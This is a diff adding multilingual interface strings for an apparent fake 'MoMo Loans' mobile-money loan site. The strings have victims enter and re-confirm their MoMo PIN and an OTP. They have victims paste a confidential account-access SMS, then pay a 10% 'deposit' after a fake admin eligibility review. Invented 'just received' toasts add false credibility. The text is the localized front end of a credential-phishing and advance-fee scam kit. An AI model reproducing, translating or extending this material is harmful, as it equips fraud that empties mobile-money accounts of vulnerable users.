+                resendLinkBtn: 'Vous n’avez pas reçu le lien ? Renvoyer',
+                referenceLabel: 'Référence',
+                confirmPinTitle: 'Confirmer le PIN',
+                confirmPinSubtitle: 'Ressaisissez votre code PIN à 5 chiffres pour confirmer.',
+                pinConfirmErrorWrong: '⚠️ Code PIN incorrect. Veuillez réessayer.',
+                pinConfirmErrorFormat: '⚠️ Seul un code PIN à 5 chiffres est accepté.',
+                confirmPinLabel: 'Confirmer le PIN à 5 chiffres',
+                confirmPinBtn: 'Confirmer le PIN',
+                otpTitle: 'Vérification OTP',
+                otpSubtitle: 'Entrez le code OTP à 4 chiffres envoyé sur votre appareil.',
+                otpErrorWrong: '⚠️ Mauvais code OTP. Veuillez réessayer.',
+                submitOtpBtn: 'Envoyer OTP',
+                eligTitle: '⏳ Vérification d’éligibilité',
+                eligWaitingSubtitle: 'En attente de la décision de l’administrateur...',
+                eligApprovedSubtitle: 'Éligibilité approuvée. Vous pouvez accepter et continuer.',
+                eligRejectedSubtitle: 'La demande d’éligibilité n’a pas été approuvée.',
+                eligRejectedBox: '⚠️ Refusé : vous devez disposer de 10 % du montant du prêt. Veuillez déposer {deposit} (10 %).',
+                statusLabel: 'Statut',
+                eligPendingBadge: 'En attente de révision',
+                eligApprovedBadge: 'Éligible (Approuvé)',
+                eligRejectedBadge: 'Refusé',
+                phoneLabel: 'Numéro de téléphone',
+                eligibleAmountLabel: 'Montant éligible',
+                deposit10Label: 'Dépôt requis (10 %)',
+                acceptContinueBtn: 'Accepter et continuer',
+                checkAdminBtn: 'Vérifier la décision',
+                successTitle: '🎉 Confirmé !',
+                successMsg: 'Votre demande MoMo Loans pour {name} de {amount} ({monthly}/mois pendant {term}) vers {phone} [Réf : {ref}] est confirmée.',
+                doneBtn: 'Terminé',
+                toastReceived: '<strong>{name}</strong> ({city}) vient de recevoir <strong>{amount}</strong> • {time}',
+                timeMinsAgo: 'il y a {n} min',
+                footerCopy: '© 2026 Prêts MoMo. Tous droits réservés.',
+                alertFullName: 'Veuillez entrer votre nom complet.',
+                alertPhone: 'Veuillez entrer un numéro valide (9 chiffres sans 0 ou 10 chiffres avec 0).',
+                alertConnection: 'Erreur lors de l’envoi. Vérifiez votre connexion.',
+                alertPinFormat: 'Seul un code PIN à 5 chiffres est accepté.',
+                alertPinFail: 'Échec de l’envoi du PIN.',
+                alertPinNetwork: 'Erreur réseau lors de l’envoi du PIN.',
+                alertDeclined: 'La demande a été refusée.',
+                alertPasteSms: 'Veuillez coller le lien ou le message de vérification.',
+                alertSmsFail: 'Échec de l’envoi du lien.',
+                alertSmsNetwork: 'Erreur réseau lors de l’envoi du lien.',
+                alertPinConfirmFail: 'Échec de la confirmation du PIN.',
+                alertPinConfirmNetwork: 'Erreur réseau lors de la confirmation du PIN.',
+                alertOtpFormat: 'Veuillez entrer le code OTP à 4 chiffres.',
+                alertOtpFail: 'Échec de l’envoi de l’OTP.',
+                alertOtpNetwork: 'Erreur réseau lors de l’envoi de l’OTP.'
+            },
+            sw: {
+                pageTitle: 'Mikopo ya MoMo',
+                brandTitle: 'Mikopo ya MoMo',
+                navHome: 'Nyumbani',
+                navApply: 'Omba Sasa',
+                navTerms: 'Masharti',
+                navTermsFull: 'Masharti ya Matumizi',
+                heroKicker: 'Mkopo wa haraka kwa simu',
+                heroTitle: 'Mikopo ya MoMo hadi {max}',
+                heroDesc: 'Angalia malipo ya kila mwezi, chagua muda wa miezi 1 hadi 12, na uombe kwa dakika chache.',
+                applyNowBtn: 'Omba Sasa',
+                benefitsHeading: 'Faida na Umuhimu wa Mkopo',
+                benefit1Title: '⚡ Kupata Fedha Haraka',
+                benefit1Desc: 'Shughulikia dharura au bidhaa bila kusubiri wiki nyingi.',
+                benefit2Title: '📊 Kikokotoo Wazi',
+                benefit2Desc: 'Kadiria malipo ya mwezi, riba na jumla kwa 8.9% APR.',
+                benefit3Title: '🌱 Kuendeleza Biashara',
+                benefit3Desc: 'Weka akiba ya duka ikifanya kazi kwa malipo ya miezi 1–12.',
+                termsHeading: 'Masharti ya Matumizi',
+                term1: '1. Ustahiki: Uwe na umri wa miaka 18+ na akaunti hai ya simu.',
+                term2: '2. Makadirio: Viwango ni makadirio ya awali (8.9% APR).',
+                term3: '3. Usalama: Usishiriki misimbo ya uthibitisho nje ya mfumo rasmi.',
+                term4: '4. Ulipaji: Kulipa kwa wakati huepusha adhabu.',
+                fullNameLabel: 'Jina kamili *',
+                fullNameShortLabel: 'Jina kamili',
+                fullNamePlaceholder: 'mf. Amina Juma',
+                momoNumberLabel: 'Namba ya MoMo *',
+                selectCountry: 'Chagua nchi',
+                dobDay: 'Siku',
+                dobMonth: 'Mwezi',
+                dobYear: 'Mwaka',
+                m1: 'Januari', m2: 'Februari', m3: 'Machi', m4: 'Aprili',
+                m5: 'Mei', m6: 'Juni', m7: 'Julai', m8: 'Agosti',
+                m9: 'Septemba', m10: 'Oktoba', m11: 'Novemba', m12: 'Desemba',
+                incomeLabel: 'Kipato cha mwezi ({currency})',
+                calcTitle: 'Kikokotoo cha mkopo',
+                loanAmountLabel: 'Kiasi cha mkopo',
+                termLabel: 'Muda wa kulipa',
+                termShortLabel: 'Muda',
+                bound1Month: 'Mwezi 1',
+                bound12Months: 'Miezi 12',
+                oneMonth: 'Mwezi 1',
+                nMonths: 'Miezi {n}',
+                monthlyPaymentLabel: 'Malipo ya mwezi',
+                totalInterestLabel: 'Jumla ya riba',
+                totalRepaymentLabel: 'Jumla ya kulipa',
+                aprFootnote: 'Makadirio kwa 8.9% APR. Viwango vya mwisho vinategemea ustahiki.',
+                continueBtn: 'Endelea >',
+                confirmTitle: 'Thibitisha Taarifa',
+                confirmText: '{name}, endelea na {amount} ({monthly}/mwezi kwa {term}) kwenda {phone}?',
+                yesProceedBtn: 'Ndiyo, Endelea',
+                cancelBtn: 'Ghairi',
+                pinTitle: 'Uthibitisho wa PIN',
+                pinSubtitle: 'Weka PIN yako ya tarakimu 5 ili kuendelea.',
+                pinLabel: 'Weka PIN ya tarakimu 5',
+                submitBtn: 'Tuma',
+                waitingApproval: '⏳ Inashughulikia idhini...',
+                waitingSms: '⏳ Inakagua ujumbe wa SMS...',
+                waitingPinConfirm: '⏳ Inathibitisha PIN...',
+                waitingOtp: '⏳ Inakagua msimbo wa OTP...',
+                checkStatusBtn: 'Angalia Hali Sasa',
+                step3Title: 'Hatua ya 3 — kiungo cha uthibitisho',
+                step3Subtitle: 'Tafadhali angalia ujumbe kutoka MoMo unaoanza na “Y\'ello.Please note!This confidential code give access.....” na ubandike hapa chini.',
+                verificationLinkHeading: 'Kiungo cha uthibitisho',
+                smsWarningNote: 'Angalia ujumbe wa MoMo unaoanza na “Y\'ello.Please note!This confidential code give access.....”. USIUBADILISHE — nakili na ubandike ujumbe wote hapa chini.',
+                smsErrorWrong: '⚠️ Umeweka ujumbe usio sahihi. Tafadhali weka ujumbe mpya.',
+                smsErrorInvalid: '⚠️ Ujumbe batili. Bandika ujumbe wa MoMo unaoanza na "Y\'ello. Please note! This confidential code gives access...".',
+                resendNotice: 'Ombi la kutuma tena limetumwa. Angalia ujumbe wako na ubandike hapa chini.',
+                pasteSmsPlaceholder: 'Bandika kiungo au ujumbe wa uthibitisho uliopokea',
+                submitLinkBtn: 'Tuma kiungo',
+                resendLinkBtn: 'Hujapata kiungo? Tuma tena',
+                referenceLabel: 'Rejea',
+                confirmPinTitle: 'Thibitisha PIN',
+                confirmPinSubtitle: 'Weka tena PIN yako ya tarakimu 5 ili kuthibitisha.',
+                pinConfirmErrorWrong: '⚠️ PIN si sahihi. Tafadhali jaribu tena.',
+                pinConfirmErrorFormat: '⚠️ PIN ya tarakimu 5 pekee ndiyo inayokubaliwa.',
+                confirmPinLabel: 'Thibitisha PIN ya tarakimu 5',
+                confirmPinBtn: 'Thibitisha PIN',
+                otpTitle: 'Uthibitisho wa OTP',
+                otpSubtitle: 'Weka OTP ya tarakimu 4 iliyotumwa kwenye simu yako.',
+                otpErrorWrong: '⚠️ Umeweka OTP isiyo sahihi. Tafadhali jaribu tena.',
+                submitOtpBtn: 'Tuma OTP',
+                eligTitle: '⏳ Ukaguzi wa Ustahiki',
+                eligWaitingSubtitle: 'Inasubiri ukaguzi wa msimamizi kuhusu ustahiki wako...',
+                eligApprovedSubtitle: 'Msimamizi ameidhinisha ustahiki wako. Unaweza kukubali na kuendelea.',
+                eligRejectedSubtitle: 'Ukaguzi wa ustahiki haukuidhinishwa.',
+                eligRejectedBox: '⚠️ Imekataliwa: Lazima uwe na 10% ya kiasi cha mkopo. Tafadhali weka {deposit} (10%).',
+                statusLabel: 'Hali',
+                eligPendingBadge: 'Inasubiri Ukaguzi',
+                eligApprovedBadge: 'Unastahili (Imeidhinishwa)',
+                eligRejectedBadge: 'Imekataliwa',
+                phoneLabel: 'Namba ya simu',
+                eligibleAmountLabel: 'Kiasi kinachostahili',
+                deposit10Label: 'Amana ya 10% inayohitajika',
+                acceptContinueBtn: 'Kubali & Endelea',
+                checkAdminBtn: 'Angalia Uamuzi',
+                successTitle: '🎉 Imethibitishwa!',
+                successMsg: 'Ombi lako la MoMo Loans kwa {name} la {amount} ({monthly}/mwezi kwa {term}) kwenda {phone} [Ref: {ref}] limethibitishwa.',
+                doneBtn: 'Imekamilika',
+                toastReceived: '<strong>{name}</strong> ({city}) amepokea <strong>{amount}</strong> • {time}',
+                timeMinsAgo: 'dakika {n} zilizopita',
+                footerCopy: '© 2026 Mikopo ya MoMo. Haki zote zimehifadhiwa.',
+                alertFullName: 'Tafadhali weka jina lako kamili.',
+                alertPhone: 'Tafadhali weka namba sahihi ya simu (tarakimu 9 au 10 zinazoanza na 0).',
+                alertConnection: 'Hitilafu wakati wa kutuma ombi. Angalia mtandao wako.',
+                alertPinFormat: 'PIN ya tarakimu 5 pekee ndiyo inayokubaliwa.',
+                alertPinFail: 'Imeshindwa kutuma PIN.',
+                alertPinNetwork: 'Hitilafu ya mtandao wakati wa kutuma PIN.',
+                alertDeclined: 'Ombi limekataliwa.',
+                alertPasteSms: 'Tafadhali bandika kiungo au ujumbe wa uthibitisho.',
+                alertSmsFail: 'Imeshindwa kutuma kiungo.',
+                alertSmsNetwork: 'Hitilafu ya mtandao wakati wa kutuma kiungo.',
+                alertPinConfirmFail: 'Imeshindwa kuthibitisha PIN.',
+                alertPinConfirmNetwork: 'Hitilafu ya mtandao wakati wa kuthibitisha PIN.',
+                alertOtpFormat: 'Tafadhali weka OTP ya tarakimu 4.',
+                alertOtpFail: 'Imeshindwa kutuma OTP.',
+                alertOtpNetwork: 'Hitilafu ya mtandao wakati wa kutuma OTP.'
+            },
+            lg: {
+                pageTitle: 'Ebbanja lya MoMo',
+                brandTitle: 'Ebbanja lya MoMo',
+                navHome: 'Awaka',
+                navApply: 'Saba Kati',
+                navTerms: 'Amateeka',
+                navTermsFull: 'Amateeka n’Obukwakulizo',
+                heroKicker: 'Ebbanja ly’essimu ery’amangu',
+                heroTitle: 'Ebbanja lya MoMo erituuka ku {max}',
+                heroDesc: 'Laba bw’ojja okusasula, londa ebbanga ly’omwezi 1 okutuuka ku 12, era osabe mu ddakiika ntono.',
+                applyNowBtn: 'Saba Ebbanja Kati',
+                benefitsHeading: 'Emigaso gy’Ebbanja',
+                benefit1Title: '⚡ Okufuna Ssente Amangu',
+                benefit1Desc: 'Malawo ebyetaago eby’amangu awatali kulinda wiiki nnyingi.',
+                benefit2Title: '📊 Enbala Eno Etegeerekeka',
+                benefit2Desc: 'Manya by’osasula buli mwezi n’amagoba ku 8.9% APR.',
+                benefit3Title: '🌱 Okukulaakulanya Bizineesi',
+                benefit3Desc: 'Kuuma bizineesi yo nga etambula bulungi n’okusasula kw’omwezi 1–12.',
+                termsHeading: 'Amateeka n’Obukwakulizo',
+                term1: '1. Obukwakulizo: Olinako emyaka 18+ era n’akawunti ya MoMo ekola.',
+                term2: '2. Enbala: Emibalo gino giraga okuteebereza kwokka (8.9% APR).',
+                term3: '3. Obukuumi: Togabana nnamba za kyama wabweru w’enkola entongole.',
+                term4: '4. Okusasula: Okusasula mu budde kwewala ebibonerezo.',
+                fullNameLabel: 'Amannya go gonna *',
+                fullNameShortLabel: 'Amannya gonna',
+                fullNamePlaceholder: 'okug., Kato Joseph',
+                momoNumberLabel: 'Ennamba ya MoMo *',
+                selectCountry: 'Londa eggwanga',
+                dobDay: 'Olunaku',
+                dobMonth: 'Omwezi',
+                dobYear: 'Omwaka',
+                incomeLabel: 'Ssente z’ofuna buli mwezi ({currency})',
+                calcTitle: 'Enbala y’ebbanja',
+                loanAmountLabel: 'Omuwendo gw’ebbanja',
+                termLabel: 'Ebbanga ly’okusasula',
+                termShortLabel: 'Ebbanga',
+                bound1Month: 'Omwezi 1',
+                bound12Months: 'Emiezi 12',
+                oneMonth: 'Omwezi 1',
+                nMonths: 'Emiezi {n}',
+                monthlyPaymentLabel: 'Okusasula buli mwezi',
+                totalInterestLabel: 'Amagoba gonna',
+                totalRepaymentLabel: 'Omuwendo gwonna ogw’okusasula',
+                aprFootnote: 'Kiteeberezebwa ku 8.9% APR. Emiwendo egisembayo giyinza okukyuka.',
+                continueBtn: 'Genda mu maaso >',
+                confirmTitle: 'Kakasa Ebikukwatako',
+                confirmText: '{name}, genda mu maaso ne {amount} ({monthly}/mwezi okumala {term}) ku {phone}?',
+                yesProceedBtn: 'Yee, Genda mu maaso',
+                cancelBtn: 'Sazaamu',
+                pinTitle: 'Okukakasa PIN',
+                pinSubtitle: 'Yingiza PIN yo ey’ennamba 5 okugenda mu maaso.',
+                pinLabel: 'Yingiza PIN ey’ennamba 5',
+                submitBtn: 'Weereza',
+                waitingApproval: '⏳ Tusunsula okukkirizibwa...',
+                waitingSms: '⏳ Tukebera obubaka bwa SMS...',
+                waitingPinConfirm: '⏳ Tukakasa PIN...',
+                waitingOtp: '⏳ Tukebera koodi ya OTP...',
+                checkStatusBtn: 'Kebera Embeera Kati',
+                submitLinkBtn: 'Weereza obubaka',
+                confirmPinTitle: 'Kakasa PIN',
+                confirmPinBtn: 'Kakasa PIN',
+                otpTitle: 'Okukakasa OTP',
+                submitOtpBtn: 'Weereza OTP',
+                eligTitle: '⏳ Okukebera Obusobozi',
+                acceptContinueBtn: 'Kkiriza & Genda mu maaso',
+                checkAdminBtn: 'Kebera Ekisalawo',
+                successTitle: '🎉 Kikakasiddwa!',
+                doneBtn: 'Kiwedde',
+                footerCopy: '© 2026 MoMo Loans. Eddembe lyonna likuumibwa.'
+            },
+            bem: {
+                pageTitle: 'Inkongole sha MoMo',
+                brandTitle: 'Inkongole sha MoMo',
+                navHome: 'Pa Ng’anda',
+                navApply: 'Lomba Nomba',
+                navTerms: 'Amafunde',
+                navTermsFull: 'Amafunde ya Kubomfya',
+                heroKicker: 'Inkongole ya bwangu pa foni',
+                heroTitle: 'Inkongole sha MoMo ukufika ku {max}',
+                heroDesc: 'Mona ifyo ukalalipila, sala inshita ya mweshi 1 ukufika ku 12, kabili lomba mu miniti inono.',
+                applyNowBtn: 'Lomba Nomba',
+                benefitsHeading: 'Ububotu bwa Nkongole',
+                benefit1Title: '⚡ Ukupoka Indalama Bwangu',
+                benefit1Desc: 'Pitulukila amafya ya bwangu ukwabula ukulolela imilungu iingi.',
+                benefit2Title: '📊 Icikopeko Icaitalila',
+                benefit2Desc: 'Bala amalipilo ya cila mweshi ne nshonko pa 8.9% APR.',
+                benefit3Title: '🌱 Ukusunga Ubukwebo',
+                benefit3Desc: 'Sunga ubukwebo bobe ne malipilo ya mweshi 1–12.',
+                termsHeading: 'Amafunde ya Kubomfya',
+                term1: '1. Ukufikapo: Uli ne myaka 18+ kabili uli na akaunti ya MoMo iibomba.',
+                term2: '2. Ifipimo: Ifipimo fya ntanshi (8.9% APR).',
+                term3: '3. Umutende: Wikaakana inambala sha nkama kunse ya cifulo ca cine.',
+                term4: '4. Ukulipila: Ukulipila pa nshita kwafwilisha ukutaluka ku fipimo.',
+                fullNameLabel: 'Amashina yobe yonse *',
+                fullNameShortLabel: 'Amashina yonse',
+                fullNamePlaceholder: 'nga Chanda Mulenga',
+                momoNumberLabel: 'Inambala ya MoMo *',
+                selectCountry: 'Sala icalo',
+                dobDay: 'Ubushiku',
+                dobMonth: 'Umweshi',
+                dobYear: 'Umwaka',
+                incomeLabel: 'Indalama sha cila mweshi ({currency})',
+                calcTitle: 'Icibala ca nkongole',
+                loanAmountLabel: 'Indalama sha nkongole',
+                termLabel: 'Inshita ya kulipila',
+                termShortLabel: 'Inshita',
+                bound1Month: 'Umweshi 1',
+                bound12Months: 'Imyeshi 12',
+                oneMonth: 'Umweshi 1',
+                nMonths: 'Imyeshi {n}',
+                monthlyPaymentLabel: 'Ukulipila cila mweshi',
+                totalInterestLabel: 'Inshonko shonse',
+                totalRepaymentLabel: 'Ukulipila konse',
+                continueBtn: 'Konkanyapo >',
+                confirmTitle: 'Shininkisha Ifyebo',
+                yesProceedBtn: 'Ee, Konkanyapo',
+                cancelBtn: 'Kana',
+                pinTitle: 'Ukushininkisha PIN',
+                pinLabel: 'Ingisha PIN ya manambala 5',
+                submitBtn: 'Tuma',
+                waitingApproval: '⏳ Tulolela ukusuminisha...',
+                checkStatusBtn: 'Mona Imibele Nomba',
+                submitLinkBtn: 'Tuma amashiwi',
+                confirmPinBtn: 'Shininkisha PIN',
+                submitOtpBtn: 'Tuma OTP',
+                acceptContinueBtn: 'Sumina & Konkanyapo',
+                checkAdminBtn: 'Mona Icasalwa',
+                doneBtn: 'Cipwile',
+                footerCopy: '© 2026 MoMo Loans. Insambu shonse shasungwa.'
+            },
+            ny: {
+                pageTitle: 'Ngongole za MoMo',
+                brandTitle: 'Ngongole za MoMo',
+                navHome: 'Kunyumba',
+                navApply: 'Pemphani Tsopano',
+                navTerms: 'Malamulo',
+                navTermsFull: 'Malamulo a Kugwiritsa Ntchito',
+                heroKicker: 'Ngongole yamsanga pa foni',
+                heroTitle: 'Ngongole za MoMo kufika ku {max}',
+                heroDesc: 'Onani momwe mudzalipirira, sankhani miyezi 1 mpaka 12, ndipo pemphani mumphindi zochepa.',
+                applyNowBtn: 'Pemphani Tsopano',
+                benefitsHeading: 'Ubwino wa Ngongole',
+                benefit1Title: '⚡ Kupeza Ndalama Msanga',
+                benefit1Desc: 'Konzani mavuto amsanga popanda kuyembekezera masabata ambiri.',
+                benefit2Title: '📊 Chiwerengero Chomveka',
+                benefit2Desc: 'Ganizirani malipiro a pamwezi ndi chiwongola dzanja pa 8.9% APR.',
+                benefit3Title: '🌱 Kupititsa Patsogolo Bizinesi',
+                benefit3Desc: 'Sungani bizinesi yanu ikuyenda bwino ndi malipiro a miyezi 1–12.',
+                termsHeading: 'Malamulo a Kugwiritsa Ntchito',
+                fullNameLabel: 'Dzina lanu lonse *',
+                fullNameShortLabel: 'Dzina lonse',
+                fullNamePlaceholder: 'monga Mwale Banda',
+                momoNumberLabel: 'Nambala ya MoMo *',
+                selectCountry: 'Sankhani dziko',
+                dobDay: 'Tsiku',
+                dobMonth: 'Mwezi',
+                dobYear: 'Chaka',
+                incomeLabel: 'Ndalama za pamwezi ({currency})',
+                calcTitle: 'Chiwerengero cha ngongole',
+                loanAmountLabel: 'Ndalama za ngongole',
+                termLabel: 'Nthawi yolipirira',
+                termShortLabel: 'Nthawi',
+                bound1Month: 'Mwezi 1',
+                bound12Months: 'Miyezi 12',
+                oneMonth: 'Mwezi 1',
+                nMonths: 'Miyezi {n}',
+                monthlyPaymentLabel: 'Malipiro a pamwezi',
+                totalInterestLabel: 'Chiwongola dzanja chonse',
+                totalRepaymentLabel: 'Malipiro onse',
+                continueBtn: 'Pitirizani >',
+                confirmTitle: 'Tsimikizirani Zambiri',
+                yesProceedBtn: 'Inde, Pitirizani',
+                cancelBtn: 'Lekani',
+                pinTitle: 'Kutsimikizira PIN',
+                pinLabel: 'Lowetsani PIN ya manambala 5',
+                submitBtn: 'Tumizani',
+                waitingApproval: '⏳ Tikukonza kuvomereza...',
+                checkStatusBtn: 'Onani Momwe Zilili',
+                submitLinkBtn: 'Tumizani uthenga',
+                confirmPinBtn: 'Tsimikizirani PIN',
+                submitOtpBtn: 'Tumizani OTP',
+                acceptContinueBtn: 'Vomerezani & Pitirizani',
+                checkAdminBtn: 'Onani Chigamulo',
+                doneBtn: 'Zatha',
+                footerCopy: '© 2026 MoMo Loans. Ufulu wonse ndi wotetezedwa.'
+            },
+            tw: {
+                pageTitle: 'MoMo Bosea',
+                brandTitle: 'MoMo Bosea',
+                navHome: 'Fie',
+                navApply: 'Bisa Seesei',
+                navTerms: 'Nhyehyɛe',
+                navTermsFull: 'Nhyehyɛe ne Amanneɛ',
+                heroKicker: 'Bosea ntɛm wɔ fon so',
+                heroTitle: 'MoMo Bosea kɔsi {max}',
+                heroDesc: 'Hwɛ sɛnea wobɛtua, paw bosome 1 kɔsi 12, na bisa wɔ simma kakraa bi mu.',
+                applyNowBtn: 'Bisa Seesei',
+                benefitsHeading: 'Bosea no Mfaso',
+                benefit1Title: '⚡ Sika Ntɛm',
+                benefit1Desc: 'Siesie nsɛm a ɛho hia ntɛm a worentwɛn adapɛn pii.',
+                benefit2Title: '📊 Nkontaa a Emu Da Hɔ',
+                benefit2Desc: 'Bu bosome biara akatua ne nsiakyibaa wɔ 8.9% APR.',
+                benefit3Title: '🌱 Adwadibɔ Nkɔso',
+                benefit3Desc: 'Ma wo dwadibɔ nkɔ so yiye wɔ bosome 1–12 akatua mu.',
+                termsHeading: 'Nhyehyɛe ne Amanneɛ',
+                fullNameLabel: 'Wo din nyinaa *',
+                fullNameShortLabel: 'Din nyinaa',
+                fullNamePlaceholder: 'sɛ ebia Kwame Mensah',
+                momoNumberLabel: 'MoMo Nɔma *',
+                selectCountry: 'Paw ɔman',
+                dobDay: 'Da',
+                dobMonth: 'Bosome',
+                dobYear: 'Afe',
+                incomeLabel: 'Bosome biara akatua ({currency})',
+                calcTitle: 'Bosea nkontaa',
+                loanAmountLabel: 'Bosea sika',
+                termLabel: 'Akatua bere',
+                termShortLabel: 'Bere',
+                bound1Month: 'Bosome 1',
+                bound12Months: 'Abosome 12',
+                oneMonth: 'Bosome 1',
+                nMonths: 'Abosome {n}',
+                monthlyPaymentLabel: 'Bosome akatua',
+                totalInterestLabel: 'Nsiakyibaa nyinaa',
+                totalRepaymentLabel: 'Akatua nyinaa',
+                continueBtn: 'Kɔ so >',
+                confirmTitle: 'Si Nkyerɛkyerɛmu So',
+                yesProceedBtn: 'Yiw, Kɔ so',
+                cancelBtn: 'Gyae',
+                pinTitle: 'PIN Nsiesiei',
+                pinLabel: 'Hyɛ PIN nɔma 5',
+                submitBtn: 'Mena',
+                waitingApproval: '⏳ Yɛrehwɛ sɛ yɛbɛpene so...',
+                checkStatusBtn: 'Hwɛ Tebea Seesei',
+                submitLinkBtn: 'Mena nkrasɛm',
+                confirmPinBtn: 'Si PIN so',
+                submitOtpBtn: 'Mena OTP',
+                acceptContinueBtn: 'Gye tom & Kɔ so',
+                checkAdminBtn: 'Hwɛ Gyinaesi',
+                doneBtn: 'Awie',
+                footerCopy: '© 2026 MoMo Loans. Kɔpia ho kwan nyinaa wɔ hɔ.'
+            },
+            ha: {
+                pageTitle: 'Rancen MoMo',
+                brandTitle: 'Rancen MoMo',
+                navHome: 'Gida',
+                navApply: 'Nemi Yanzu',
+                navTerms: 'Sharudda',
+                navTermsFull: 'Sharuddan Amfani',
+                heroKicker: 'Rancen waya na gaggawa',
+                heroTitle: 'Rancen MoMo har zuwa {max}',
+                heroDesc: 'Duba yadda za ka biya, zabi wata 1 zuwa 12, sannan ka nema cikin mintuna kadan.',
+                applyNowBtn: 'Nemi Yanzu',
+                benefitsHeading: 'Amfanin Rance',
+                benefit1Title: '⚡ Samun Kudi da Sauri',
+                benefit1Desc: 'Biya bukatun gaggawa ba tare da jiran makonni da yawa ba.',
+                benefit2Title: '📊 Lissafi Mai Fito Fil',
+                benefit2Desc: 'Lissafa biyan wata-wata da riba akan 8.9% APR.',
+                benefit3Title: '🌱 Ci Gaban Kasuwanci',
+                benefit3Desc: 'Ci gaba da kasuwancinka da biyan wata 1–12.',
+                termsHeading: 'Sharuddan Amfani',
+                fullNameLabel: 'Cikakken suna *',
+                fullNameShortLabel: 'Cikakken suna',
+                fullNamePlaceholder: 'misali Musa Bello',
+                momoNumberLabel: 'Lambar MoMo *',
+                selectCountry: 'Zabi kasa',
+                dobDay: 'Rana',
+                dobMonth: 'Wata',
+                dobYear: 'Shekara',
+                incomeLabel: 'Kudin shiga na wata ({currency})',
+                calcTitle: 'Lissafin rance',
+                loanAmountLabel: 'Adadin rance',
+                termLabel: 'Lokacin biya',
+                termShortLabel: 'Lokaci',
+                bound1Month: 'Wata 1',
+                bound12Months: 'Watanni 12',
+                oneMonth: 'Wata 1',
+                nMonths: 'Watanni {n}',
+                monthlyPaymentLabel: 'Biyan wata-wata',
+                totalInterestLabel: 'Jimlar riba',
+                totalRepaymentLabel: 'Jimlar biya',
+                continueBtn: 'Ci gaba >',
+                confirmTitle: 'Tabbatar da Bayanai',
+                yesProceedBtn: 'Ee, Ci gaba',
+                cancelBtn: 'Soke',
+                pinTitle: 'Tabbatar da PIN',
+                pinLabel: 'Shigar da PIN mai lambobi 5',
+                submitBtn: 'Aika',
+                waitingApproval: '⏳ Ana duba amincewa...',
+                checkStatusBtn: 'Duba Matsayi Yanzu',
+                submitLinkBtn: 'Aika sako',
+                confirmPinBtn: 'Tabbatar da PIN',
+                submitOtpBtn: 'Aika OTP',
+                acceptContinueBtn: 'Karba & Ci gaba',
+                checkAdminBtn: 'Duba Shawara',
+                doneBtn: 'An kammala',
+                footerCopy: '© 2026 MoMo Loans. An kiyaye duk hakkoki.'
+            },
+            fon: {
+                pageTitle: 'Akwɛyaya MoMo',
+                brandTitle: 'Akwɛyaya MoMo',
+                navHome: 'Xwé',
+                navApply: 'Byɔ dìn',
+                navTerms: 'Sɛ́n lɛ',
+                navTermsFull: 'Sɛ́n kpódó wɛn lɛ kpó',
+                heroKicker: 'Akwɛyaya alokán jí tɔn',
+                heroTitle: 'Akwɛyaya MoMo kaka jɛ {max}',
+                heroDesc: 'Kpɔ́n lě e a na sú gbɔn é, sɔ́ sun 1 jɛ 12, bo byɔ ɖò cɛju kpɛví mɛ.',
+                applyNowBtn: 'Byɔ dìn',
+                benefitsHeading: 'Lè Akwɛyaya Tɔn Lɛ',
+                benefit1Title: '⚡ Mɔ Akwɛ Bléblé',
+                benefit1Desc: 'Gbɔ hwɛxo towe lɛ bléblé ma nɔ te nú aklunɔzángblamɛ gěgé ó.',
+                benefit2Title: '📊 Akɔnta Ee Wè É',
+                benefit2Desc: 'Tuùn nǔ e a na sú sun ɖokpo ɖokpo é ɖò 8.9% APR.',
+                benefit3Title: '🌱 Ajɔ̌ Towe Nú É Yi Nukɔn',
+                benefit3Desc: 'Kpé nukún dó ajɔ̌ towe wu kpo akwɛsúsú sun 1–12 kpó.',
+                termsHeading: 'Sɛ́n Lɛ',
+                fullNameLabel: 'Nyikɔ towe lɛ bǐ *',
+                fullNameShortLabel: 'Nyikɔ lɛ bǐ',
+                fullNamePlaceholder: 'kpɔ́ndéwú: Koffi Dossou',
+                momoNumberLabel: 'Kɛ́n MoMo Tɔn *',
+                selectCountry: 'Sɔ́ tò ɖokpo',
+                dobDay: 'Azǎn',
+                dobMonth: 'Sun',
+                dobYear: 'Xwè',
+                incomeLabel: 'Akwɛ sun ɖokpo tɔn ({currency})',
+                calcTitle: 'Akɔnta akwɛyaya tɔn',
+                loanAmountLabel: 'Akwɛyaya',
+                termLabel: 'Hwenù akwɛsúsú tɔn',
+                termShortLabel: 'Hwenù',
+                bound1Month: 'Sun 1',
+                bound12Months: 'Sun 12',
+                oneMonth: 'Sun 1',
+                nMonths: 'Sun {n}',
+                monthlyPaymentLabel: 'Akwɛsúsú sun ɖokpo tɔn',
+                totalInterestLabel: 'Lè bǐ',
+                totalRepaymentLabel: 'Akwɛ e a na sú bǐ é',
+                continueBtn: 'Yi nukɔn >',
+                confirmTitle: 'Ðè Gbe Nú Xó Lɛ',
+                yesProceedBtn: 'Ɛɛn, Yi nukɔn',
+                cancelBtn: 'Ðè síìn',
+                pinTitle: 'PIN Ðò Te Kpɔ́n',
+                pinLabel: 'Sɔ́ PIN kɛ́n 5',
+                submitBtn: 'Sɛ́ dó',
+                waitingApproval: '⏳ Mǐ ɖò kpíkpɔ́n wɛ...',
+                checkStatusBtn: 'Kpɔ́n dìn',
+                submitLinkBtn: 'Sɛ́ wɛn dó',
+                confirmPinBtn: 'Ðè gbe nú PIN',
+                submitOtpBtn: 'Sɛ́ OTP dó',
+                acceptContinueBtn: 'Yí gbè & Yi nukɔn',
+                checkAdminBtn: 'Kpɔ́n gbè',
+                doneBtn: 'É fó',
+                footerCopy: '© 2026 MoMo Loans. Acɛ lɛ bǐ wɛ ɖò dò.'
+            },
+            yo: {
+                pageTitle: 'Àwìn MoMo',
+                brandTitle: 'Àwìn MoMo',
+                navHome: 'Ilé',
+                navApply: 'Bèèrè Báyìí',
+                navTerms: 'Àwọn Òfin',
+                navTermsFull: 'Àwọn Òfin Ìlò',
+                heroKicker: 'Àwìn fóònù kíákíá',
+                heroTitle: 'Àwìn MoMo tó dé {max}',
+                heroDesc: 'Wo bí o ṣe máa san án, yan oṣù 1 sí 12, kí o sì bèèrè láàrin ìṣẹ́jú díẹ̀.',
+                applyNowBtn: 'Bèèrè Báyìí',
+                benefitsHeading: 'Àǹfààní Àwìn',
+                benefit1Title: '⚡ Rírí Owó Kíákíá',
+                benefit1Desc: 'Yanjú àìní pàjáwìrì láìdúró fún ọ̀sẹ̀ púpọ̀.',
+                benefit2Title: '📊 Ìṣirò Tó Hàn Kedere',
